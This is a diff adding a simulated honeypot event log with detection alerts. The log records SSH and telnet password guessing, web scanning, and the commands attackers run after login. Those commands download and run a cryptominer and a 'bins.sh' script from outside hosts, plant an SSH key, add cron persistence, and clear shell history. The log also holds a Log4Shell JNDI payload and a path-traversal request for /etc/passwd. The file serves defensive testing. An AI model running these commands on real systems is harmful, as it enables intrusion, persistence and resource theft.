@@ -1,0 +1,2343 @@
+{
+ "recorded": "2026-12-15T03:03:11.379Z",
+ "sensor": "hp-chile-1",
+ "honeypot": {
+  "label": "Honeypot (Iquique, Chile)",
+  "lat": -20.21,
+  "lon": -70.15
+ },
+ "simulated": true,
+ "events": [
+  {
+   "i": 1,
+   "t": 3.561,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 2,
+   "t": 3.618,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 3,
+   "t": 3.621,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "123123"
+  },
+  {
+   "i": 4,
+   "t": 3.874,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "password"
+  },
+  {
+   "i": 5,
+   "t": 4.126,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "qwerty"
+  },
+  {
+   "i": 6,
+   "t": 4.378,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 7,
+   "t": 4.383,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 8,
+   "t": 4.384,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "toor"
+  },
+  {
+   "i": 9,
+   "t": 4.428,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 10,
+   "t": 4.636,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "root"
+  },
+  {
+   "i": 11,
+   "t": 4.888,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "1q2w3e"
+  },
+  {
+   "i": 12,
+   "t": 5.139,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 13,
+   "t": 5.144,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 14,
+   "t": 5.145,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "admin123"
+  },
+  {
+   "i": 15,
+   "t": 5.189,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 16,
+   "t": 5.396,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "111111"
+  },
+  {
+   "i": 17,
+   "t": 5.648,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "abc123"
+  },
+  {
+   "i": 18,
+   "t": 5.9,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 19,
+   "t": 5.944,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 20,
+   "t": 5.95,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 21,
+   "t": 5.991,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "letmein"
+  },
+  {
+   "i": 22,
+   "t": 6.242,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "12345"
+  },
+  {
+   "i": 23,
+   "t": 6.496,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "P@ssw0rd"
+  },
+  {
+   "i": 24,
+   "t": 6.747,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 25,
+   "t": 6.793,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 26,
+   "t": 6.793,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "changeme"
+  },
+  {
+   "i": 27,
+   "t": 6.797,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 28,
+   "t": 7.045,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "test"
+  },
+  {
+   "i": 29,
+   "t": 7.297,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 30,
+   "t": 7.303,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 31,
+   "t": 7.304,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "123123"
+  },
+  {
+   "i": 32,
+   "t": 7.347,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 33,
+   "t": 7.557,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "password"
+  },
+  {
+   "i": 34,
+   "t": 7.774,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 35,
+   "t": 7.78,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 36,
+   "t": 7.781,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "oracle",
+   "password": "oracle"
+  },
+  {
+   "i": 37,
+   "t": 7.809,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "qwerty"
+  },
+  {
+   "i": 38,
+   "t": 8.06,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 39,
+   "t": 8.105,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 40,
+   "t": 8.105,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "toor"
+  },
+  {
+   "i": 41,
+   "t": 8.11,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 42,
+   "t": 8.183,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 43,
+   "t": 8.184,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 44,
+   "t": 8.187,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 45,
+   "t": 8.188,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "postgres",
+   "password": "postgres"
+  },
+  {
+   "i": 46,
+   "t": 8.357,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "root"
+  },
+  {
+   "i": 47,
+   "t": 8.589,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 48,
+   "t": 8.589,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 49,
+   "t": 8.594,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 50,
+   "t": 8.595,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "git",
+   "password": "git"
+  },
+  {
+   "i": 51,
+   "t": 8.609,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "1q2w3e"
+  },
+  {
+   "i": 52,
+   "t": 8.861,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 53,
+   "t": 8.909,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 54,
+   "t": 8.91,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 55,
+   "t": 8.951,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "admin123"
+  },
+  {
+   "i": 56,
+   "t": 8.996,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 57,
+   "t": 8.998,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 58,
+   "t": 9.0,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 59,
+   "t": 9.001,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "deploy",
+   "password": "deploy123"
+  },
+  {
+   "i": 60,
+   "t": 9.068,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 61,
+   "t": 9.121,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 62,
+   "t": 9.122,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "iquique"
+  },
+  {
+   "i": 63,
+   "t": 9.203,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "111111"
+  },
+  {
+   "i": 64,
+   "t": 9.403,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 65,
+   "t": 9.403,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 66,
+   "t": 9.449,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 67,
+   "t": 9.45,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "ftpuser",
+   "password": "ftpuser"
+  },
+  {
+   "i": 68,
+   "t": 9.454,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "abc123"
+  },
+  {
+   "i": 69,
+   "t": 9.706,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 70,
+   "t": 9.711,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 71,
+   "t": 9.711,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "letmein"
+  },
+  {
+   "i": 72,
+   "t": 9.757,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 73,
+   "t": 9.851,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 74,
+   "t": 9.852,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 75,
+   "t": 9.858,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "minecraft",
+   "password": "minecraft"
+  },
+  {
+   "i": 76,
+   "t": 9.858,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 77,
+   "t": 9.963,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "12345"
+  },
+  {
+   "i": 78,
+   "t": 10.215,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "P@ssw0rd"
+  },
+  {
+   "i": 79,
+   "t": 10.259,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 80,
+   "t": 10.26,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 81,
+   "t": 10.305,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 82,
+   "t": 10.347,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "hadoop",
+   "password": "hadoop"
+  },
+  {
+   "i": 83,
+   "t": 10.467,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 84,
+   "t": 10.513,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 85,
+   "t": 10.516,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 86,
+   "t": 10.554,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "changeme"
+  },
+  {
+   "i": 87,
+   "t": 10.749,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 88,
+   "t": 10.749,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 89,
+   "t": 10.797,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 90,
+   "t": 10.798,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "user",
+   "password": "user1234"
+  },
+  {
+   "i": 91,
+   "t": 10.806,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "admin",
+   "password": "test"
+  },
+  {
+   "i": 92,
+   "t": 11.098,
+   "ip": "172.30.0.21",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 93,
+   "t": 11.144,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 94,
+   "t": 11.189,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 95,
+   "t": 11.191,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "login_success",
+   "username": "root",
+   "password": "123456"
+  },
+  {
+   "i": 96,
+   "t": 11.199,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 97,
+   "t": 11.2,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 98,
+   "t": 11.204,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 99,
+   "t": 11.205,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "test",
+   "password": "test"
+  },
+  {
+   "i": 100,
+   "t": 11.239,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "command",
+   "username": "root",
+   "command": "uname -a"
+  },
+  {
+   "i": 101,
+   "t": 11.607,
+   "ip": "172.30.0.22",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 102,
+   "t": 11.684,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "command",
+   "username": "root",
+   "command": "cat /proc/cpuinfo | grep name | wc -l"
+  },
+  {
+   "i": 103,
+   "t": 12.088,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "command",
+   "username": "root",
+   "command": "cd /tmp"
+  },
+  {
+   "i": 104,
+   "t": 12.49,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "command",
+   "username": "root",
+   "command": "wget http://203.0.113.50/xmrig -O /tmp/.kswapd"
+  },
+  {
+   "i": 105,
+   "t": 12.894,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "command",
+   "username": "root",
+   "command": "chmod +x /tmp/.kswapd"
+  },
+  {
+   "i": 106,
+   "t": 12.94,
+   "ip": "172.30.0.29",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/",
+   "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Firefox/133.0",
+   "status": 200
+  },
+  {
+   "i": 107,
+   "t": 13.297,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "command",
+   "username": "root",
+   "command": "nohup /tmp/.kswapd -o stratum+tcp://pool.example.net:3333 -u wallet1 &"
+  },
+  {
+   "i": 108,
+   "t": 13.701,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "command",
+   "username": "root",
+   "command": "exit"
+  },
+  {
+   "i": 109,
+   "t": 13.701,
+   "ip": "172.30.0.23",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 110,
+   "t": 13.942,
+   "ip": "172.30.0.29",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/favicon.ico",
+   "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Firefox/133.0",
+   "status": 404
+  },
+  {
+   "i": 111,
+   "t": 14.124,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 112,
+   "t": 14.13,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 113,
+   "t": 14.13,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "chile2026"
+  },
+  {
+   "i": 114,
+   "t": 14.136,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 115,
+   "t": 14.945,
+   "ip": "172.30.0.29",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/robots.txt",
+   "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Firefox/133.0",
+   "status": 404
+  },
+  {
+   "i": 116,
+   "t": 17.155,
+   "ip": "172.30.0.24",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 117,
+   "t": 17.201,
+   "ip": "172.30.0.24",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 118,
+   "t": 17.202,
+   "ip": "172.30.0.24",
+   "proto": "ssh",
+   "event": "login_success",
+   "username": "pi",
+   "password": "raspberry"
+  },
+  {
+   "i": 119,
+   "t": 17.251,
+   "ip": "172.30.0.24",
+   "proto": "ssh",
+   "event": "command",
+   "username": "pi",
+   "command": "mkdir -p ~/.ssh"
+  },
+  {
+   "i": 120,
+   "t": 17.698,
+   "ip": "172.30.0.24",
+   "proto": "ssh",
+   "event": "command",
+   "username": "pi",
+   "command": "echo \"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQCexampleonlynotarealkey simulated\" >> ~/.ssh/authorized_keys"
+  },
+  {
+   "i": 121,
+   "t": 18.107,
+   "ip": "172.30.0.24",
+   "proto": "ssh",
+   "event": "command",
+   "username": "pi",
+   "command": "(crontab -l 2>/dev/null; echo \"*/5 * * * * /tmp/.x\") | crontab -"
+  },
+  {
+   "i": 122,
+   "t": 18.512,
+   "ip": "172.30.0.24",
+   "proto": "ssh",
+   "event": "command",
+   "username": "pi",
+   "command": "unset HISTFILE; history -c"
+  },
+  {
+   "i": 123,
+   "t": 18.915,
+   "ip": "172.30.0.24",
+   "proto": "ssh",
+   "event": "command",
+   "username": "pi",
+   "command": "exit"
+  },
+  {
+   "i": 124,
+   "t": 18.915,
+   "ip": "172.30.0.24",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 125,
+   "t": 19.132,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 126,
+   "t": 19.144,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 127,
+   "t": 19.177,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 128,
+   "t": 19.178,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "zofri"
+  },
+  {
+   "i": 129,
+   "t": 20.852,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "connect"
+  },
+  {
+   "i": 130,
+   "t": 20.853,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "login_failed",
+   "username": "root",
+   "password": "xc3511"
+  },
+  {
+   "i": 131,
+   "t": 21.354,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "login_failed",
+   "username": "root",
+   "password": "888888"
+  },
+  {
+   "i": 132,
+   "t": 21.855,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "login_success",
+   "username": "admin",
+   "password": "admin"
+  },
+  {
+   "i": 133,
+   "t": 21.855,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "command",
+   "username": "admin",
+   "command": "enable"
+  },
+  {
+   "i": 134,
+   "t": 22.256,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "command",
+   "username": "admin",
+   "command": "system"
+  },
+  {
+   "i": 135,
+   "t": 22.657,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "command",
+   "username": "admin",
+   "command": "shell"
+  },
+  {
+   "i": 136,
+   "t": 23.058,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "command",
+   "username": "admin",
+   "command": "sh"
+  },
+  {
+   "i": 137,
+   "t": 23.459,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "command",
+   "username": "admin",
+   "command": "/bin/busybox HCHILE"
+  },
+  {
+   "i": 138,
+   "t": 23.86,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "command",
+   "username": "admin",
+   "command": "cd /tmp; wget http://203.0.113.77/bins.sh; chmod 777 bins.sh; sh bins.sh"
+  },
+  {
+   "i": 139,
+   "t": 24.179,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 140,
+   "t": 24.184,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 141,
+   "t": 24.184,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "cavancha"
+  },
+  {
+   "i": 142,
+   "t": 24.192,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 143,
+   "t": 24.261,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "command",
+   "username": "admin",
+   "command": "exit"
+  },
+  {
+   "i": 144,
+   "t": 24.261,
+   "ip": "172.30.0.25",
+   "proto": "telnet",
+   "event": "disconnect"
+  },
+  {
+   "i": 145,
+   "t": 25.043,
+   "ip": "172.30.0.26",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/",
+   "user_agent": "Mozilla/5.0 zgrab/0.x",
+   "status": 200
+  },
+  {
+   "i": 146,
+   "t": 25.346,
+   "ip": "172.30.0.26",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/.env",
+   "user_agent": "Mozilla/5.0 zgrab/0.x",
+   "status": 404
+  },
+  {
+   "i": 147,
+   "t": 25.648,
+   "ip": "172.30.0.26",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/wp-login.php",
+   "user_agent": "Mozilla/5.0 zgrab/0.x",
+   "status": 404
+  },
+  {
+   "i": 148,
+   "t": 25.95,
+   "ip": "172.30.0.26",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/phpmyadmin/index.php",
+   "user_agent": "Mozilla/5.0 zgrab/0.x",
+   "status": 404
+  },
+  {
+   "i": 149,
+   "t": 26.253,
+   "ip": "172.30.0.26",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/.git/config",
+   "user_agent": "Mozilla/5.0 zgrab/0.x",
+   "status": 404
+  },
+  {
+   "i": 150,
+   "t": 26.555,
+   "ip": "172.30.0.26",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/HNAP1/",
+   "user_agent": "Mozilla/5.0 zgrab/0.x",
+   "status": 404
+  },
+  {
+   "i": 151,
+   "t": 26.858,
+   "ip": "172.30.0.26",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/boaform/admin/formLogin",
+   "user_agent": "Mozilla/5.0 zgrab/0.x",
+   "status": 404
+  },
+  {
+   "i": 152,
+   "t": 27.16,
+   "ip": "172.30.0.26",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/actuator/health",
+   "user_agent": "Mozilla/5.0 zgrab/0.x",
+   "status": 404
+  },
+  {
+   "i": 153,
+   "t": 28.343,
+   "ip": "172.30.0.27",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/",
+   "user_agent": "${jndi:ldap://203.0.113.9:1389/Exploit}",
+   "status": 200
+  },
+  {
+   "i": 154,
+   "t": 28.653,
+   "ip": "172.30.0.27",
+   "proto": "http",
+   "event": "http_request",
+   "method": "GET",
+   "path": "/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd",
+   "user_agent": "curl/8.5.0",
+   "status": 404
+  },
+  {
+   "i": 155,
+   "t": 28.956,
+   "ip": "172.30.0.27",
+   "proto": "http",
+   "event": "http_request",
+   "username": "admin",
+   "password": "admin",
+   "method": "POST",
+   "path": "/login",
+   "user_agent": "curl/8.5.0",
+   "status": 401
+  },
+  {
+   "i": 156,
+   "t": 29.186,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "connect"
+  },
+  {
+   "i": 157,
+   "t": 29.198,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "disconnect"
+  },
+  {
+   "i": 158,
+   "t": 29.236,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "client_version"
+  },
+  {
+   "i": 159,
+   "t": 29.278,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "login_failed",
+   "username": "root",
+   "password": "tamarugal"
+  },
+  {
+   "i": 160,
+   "t": 34.294,
+   "ip": "172.30.0.28",
+   "proto": "ssh",
+   "event": "disconnect"
+  }
+ ],
+ "alerts": [
+  {
+   "rule": "hp_ssh_bruteforce",
+   "title": "SSH password guessing from one address",
+   "level": "high",
+   "techniques": [
+    "T1110.001"
+   ],
+   "tactics": [
+    "credential-access"
+   ],
+   "ts": "2026-12-15T03:03:17.370Z",
+   "src_ip": "172.30.0.21",
+   "proto": "ssh",
+   "events": [
+    3,
+    4,
+    5,
+    8,
+    10,
+    11,
+    14,
+    16,
+    17,
+    21
+   ],
+   "amount": 10,
+   "first_ts": "2026-12-15T03:03:15.000Z",
+   "evidence": "10 refused logins within 60 s",
+   "t": 5.991
+  },
+  {
+   "rule": "hp_ssh_bruteforce",
+   "title": "SSH password guessing from one address",
+   "level": "high",
+   "techniques": [
+    "T1110.001"
+   ],
+   "tactics": [
+    "credential-access"
+   ],
+   "ts": "2026-12-15T03:03:19.988Z",
+   "src_ip": "172.30.0.21",
+   "proto": "ssh",
+   "events": [
+    22,
+    23,
+    26,
+    28,
+    31,
+    33,
+    37,
+    40,
+    46,
+    51
+   ],
+   "amount": 10,
+   "first_ts": "2026-12-15T03:03:17.621Z",
+   "evidence": "10 refused logins within 60 s",
+   "t": 8.609
+  },
+  {
+   "rule": "hp_credential_stuffing",
+   "title": "SSH logins with many different usernames from one address",
+   "level": "high",
+   "techniques": [
+    "T1110.004"
+   ],
+   "tactics": [
+    "credential-access"
+   ],
+   "ts": "2026-12-15T03:03:22.177Z",
+   "src_ip": "172.30.0.22",
+   "proto": "ssh",
+   "events": [
+    36,
+    45,
+    50,
+    59,
+    67,
+    75,
+    82,
+    90
+   ],
+   "amount": 8,
+   "first_ts": "2026-12-15T03:03:19.160Z",
+   "evidence": "8 different username values within 120 s",
+   "t": 10.798
+  },
+  {
+   "rule": "hp_default_account_login",
+   "title": "Login with a default account and weak password",
+   "level": "high",
+   "techniques": [
+    "T1078.001"
+   ],
+   "tactics": [
+    "initial-access",
+    "persistence"
+   ],
+   "ts": "2026-12-15T03:03:22.570Z",
+   "src_ip": "172.30.0.23",
+   "proto": "ssh",
+   "events": [
+    95
+   ],
+   "evidence": "ssh login root:123456",
+   "t": 11.191
+  },
+  {
+   "rule": "hp_discovery_commands",
+   "title": "System information discovery after login",
+   "level": "medium",
+   "techniques": [
+    "T1082"
+   ],
+   "tactics": [
+    "discovery"
+   ],
+   "ts": "2026-12-15T03:03:22.618Z",
+   "src_ip": "172.30.0.23",
+   "proto": "ssh",
+   "events": [
+    100
+   ],
+   "evidence": "uname -a",
+   "t": 11.239
+  },
+  {
+   "rule": "hp_discovery_commands",
+   "title": "System information discovery after login",
+   "level": "medium",
+   "techniques": [
+    "T1082"
+   ],
+   "tactics": [
+    "discovery"
+   ],
+   "ts": "2026-12-15T03:03:23.063Z",
+   "src_ip": "172.30.0.23",
+   "proto": "ssh",
+   "events": [
+    102
+   ],
+   "evidence": "cat /proc/cpuinfo | grep name | wc -l",
+   "t": 11.684
+  },
+  {
+   "rule": "hp_cryptominer",
+   "title": "Cryptocurrency miner started",
+   "level": "high",
+   "techniques": [
+    "T1496"
+   ],
+   "tactics": [
+    "impact"
+   ],
+   "ts": "2026-12-15T03:03:23.869Z",
